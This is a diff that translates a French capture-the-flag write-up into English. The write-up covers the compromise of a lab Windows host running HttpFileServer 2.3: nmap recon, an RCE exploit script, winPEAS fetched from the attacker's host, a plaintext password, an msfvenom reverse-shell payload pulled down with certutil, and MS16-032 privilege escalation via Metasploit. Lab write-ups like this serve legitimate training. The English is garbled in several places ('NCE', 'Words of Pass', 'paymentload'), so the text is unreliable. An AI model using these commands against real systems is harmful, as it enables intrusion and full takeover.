@@ -34,21 +34,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2469).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2470).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap --open -p- -sS --min-rate 5000 -vvv -n -Pn 10.10.10.8 -oG allPorts
@@ -56,15 +56,15 @@ nmap --open -p- -sS --min-rate 5000 -vvv -n -Pn 10.10.10.8 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{2A4D02E9-3F5C-40F4-AA42-05F0A0DD3E29}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (80)
+Using the extractPorts function to in a concise format display open ports and copy them into the clipboard (80)
 
 <figure><img src="../../../.gitbook/assets/image (2471).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port Version Scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p80 10.10.10.8 -oN targeted
@@ -72,7 +72,7 @@ nmap -sCV -p80 10.10.10.8 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2472).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/{E147D6CF-06B9-40E8-8BF6-7B51ADAB6152}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -80,15 +80,15 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 ### **Port 80 : HttpFileServer 2.3**
 
-Un serveur web HttpFileServer 2.3 a été découvert. Après recherche, cette version est vulnérable à une exécution de code à distance (RCE).
+A web server HttpFileServer 2.3 was discovered. After searching, this version is vulnerable to remote code execution (NCE).
 
 <figure><img src="../../../.gitbook/assets/{731A3DDC-DEAA-4E3E-AA5C-B44C842E17CD}.png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (2473).png" alt="" width="503"><figcaption></figcaption></figure>
 
-### **Recherche de l'Exploit**
+### **Exploit research**
 
-Commande :
+Command:
 
 ```bash
 searchsploit -m windows/remote/49584.py
@@ -96,18 +96,18 @@ searchsploit -m windows/remote/49584.py
 
 {% embed url="https://www.exploit-db.com/exploits/39161" %}
 
-**Script Python Personnalisé**
+**Python Script Custom**
 
 <figure><img src="../../../.gitbook/assets/image (2474).png" alt=""><figcaption></figcaption></figure>
 
-**Script Python Personnalisé**
+**Python Script Custom**
 
-Le script doit être modifié pour inclure les paramètres suivants :
+The script must be modified to include the following parameters:
 
 * `LHOST` : votre IP locale (VPN).
-* `LPORT` : port local d'écoute (ex. 4444).
+* `LPORT`: local listening port (ex. 4444).
 * `RHOST` : IP de la cible.
-* `RPORT` : port du service vulnérable (ex. 80).
+* `RPORT`: port of vulnerable service (e.g. 80).
 
 ```python
 import base64
@@ -149,7 +149,7 @@ print("\nListening for connection...")
 os.system(f'nc -nlvp {lport}')
 ```
 
-Mettez votre machine en écoute :
+Listen to your machine:
 
 ```bash
 rlwrap nc -nlvp 4444
@@ -163,13 +163,13 @@ rlwrap nc -nlvp 4444
 
 ## **Privilege Escalation**
 
-### **Reconnaissance winPEAS** <a href="#reconnaissance-avec-win-peacex64.exe" id="reconnaissance-avec-win-peacex64.exe"></a>
+### **Recognition winPEAS** <a href="#reconnaissance-avec-win-peacex64.exe" id="reconnaissance-avec-win-peacex64.exe"></a>
 
-Nous avons lancé l'outil winPEAS pour effectuer une reconnaissance sur la machine cible via winrm. L'objectif est de découvrir des informations sensibles et d'identifier des vulnérabilités potentielles.
+We launched the winPEAS tool to perform recognition on the target machine via winrm. The aim is to discover sensitive information and identify potential vulnerabilities.
 
 {% embed url="https://github.com/carlospolop/PEASS-ng/releases/tag/20220717" %}
 
-**Téléchargement et exécution de l'outil winPEAS**
+**Download and run winPEAS**
 
 ```
 Invoke-WebRequest -Uri "http://10.10.14.12/winPEASx64.exe" -OutFile "winPEAS.exe"
@@ -178,21 +178,21 @@ Invoke-WebRequest -Uri "http://10.10.14.12/winPEASx64.exe" -OutFile "winPEAS.exe
 
 <figure><img src="../../../.gitbook/assets/{B96B1BEF-3D88-4DE0-8DF3-1D78B38CB2FD}.png" alt=""><figcaption></figcaption></figure>
 
-Cela a permis de découvrir des informations critiques, telles que des mots de passe et des détails sur la version du système d'exploitation.
+This allowed us to discover critical information, such as passwords and details about the version of the operating system.
 
 <figure><img src="../../../.gitbook/assets/{14CF745C-F1A6-42BF-AE0E-A392FC2358A1}.png" alt=""><figcaption></figcaption></figure>
 
-**Découverte de Mots de Passe**
+**Discovered Words of Pass**
 
 `kostas:kdeEjDowkS*`
 
-En outre, l'outil a révélé que la machine exécutait Windows Server 2012 R2 Standard, une version vulnérable avec un exploit associé pour l'escalade de privilèges via le noyau.
+In addition, the tool revealed that the machine was running Windows Server 2012 R2 Standard, a vulnerable version with an associated exploit for climbing privileges via the kernel.
 
 <figure><img src="../../../.gitbook/assets/{658C8C8D-AFCC-4458-A750-A49B85BEF8C8}.png" alt=""><figcaption></figcaption></figure>
 
 ### Kernel Explotation:
 
-Nous avons recherché des exploits spécifiques à Windows Server 2012 R2 pour l'escalade locale des privilèges. L'exploit **MS16-032** s'est avéré être pertinent pour cette version de Windows.
+We looked for specific Windows Server 2012 R2 exploits for local escalation of privileges. The **MS16-032** exploit proved to be relevant for this version of Windows.
 
 {% embed url="https://github.com/SecWiki/windows-kernel-exploits" %}
 
@@ -202,9 +202,9 @@ Nous avons recherché des exploits spécifiques à Windows Server 2012 R2 pour l
 
 ### **Reverse Shell via Metasploit**
 
-Nous avons ensuite créé un fichier .exe pour établir une reverse shell depuis Metasploit. Les étapes suivantes ont été suivies :
+We then created a.exe file to establish a shell reverse from Metasploit. The following steps were taken:
 
-Mise en écoute sur Metasploit :
+Listening to Metasploit:
 
 ```bash
 use exploit/multi/handler
@@ -214,12 +214,12 @@ set LPORT 4444
 exploit -j
 ```
 
-Création du payload `shell.exe` avec la commande suivante :
+Create payload `shell.exe` with the following command:
 
 <pre class="language-bash"><code class="lang-bash"><strong>msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.12 LPORT=4444 -f exe -o shell.exe
 </strong></code></pre>
 
-Transfert du payload à l'aide d'un serveur HTTP Python et de `certutil` :
+Transfer paymentload using a Python HTTP server and `certutil`:
 
 ```bash
 python3 -m http.server
@@ -229,19 +229,19 @@ python3 -m http.server
 certutil.exe -f -urlcache -split http://10.10.14.12:8000/shell.exe
 ```
 
-Une fois le fichier transféré, nous avons réussi à établir une session Meterpreter (session 1).
+Once the file was transferred, we managed to establish a Meterpreter session (session 1).
 
 <figure><img src="../../../.gitbook/assets/{E5EC4AAC-05B1-49B0-A905-6BE38E958335}.png" alt=""><figcaption></figcaption></figure>
 
 ### **Exploitation Vulnerability MS16-032**
 
-Après avoir obtenu l'accès à la machine, nous avons recherché l'exploit vulnérable dans Metasploit :
+After obtaining access to the machine, we looked for the vulnerable exploit in Metasploit:
 
 `exploit/windows/local/ms16_032_secondary_logon_handle_privesc`
 
 <figure><img src="../../../.gitbook/assets/{C17F2E45-D535-442F-8595-F9E1656ECA02}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Nous avons configuré les sessions, défini `LHOST` et `LPORT`, et choisi la cible Windows x64 pour éviter tout conflit. Après l'exécution de l'exploit, nous avons obtenu un accès complet au système cible.
+We set sessions, set `LHOST` and `LPORT`, and select the Windows x64 target to avoid conflict. After the exploit was completed, we obtained full access to the target system.
 
 <figure><img src="../../../.gitbook/assets/{B41B6ED5-23DE-4E9C-8FB5-914445EE515F}.png" alt=""><figcaption></figcaption></figure>
 
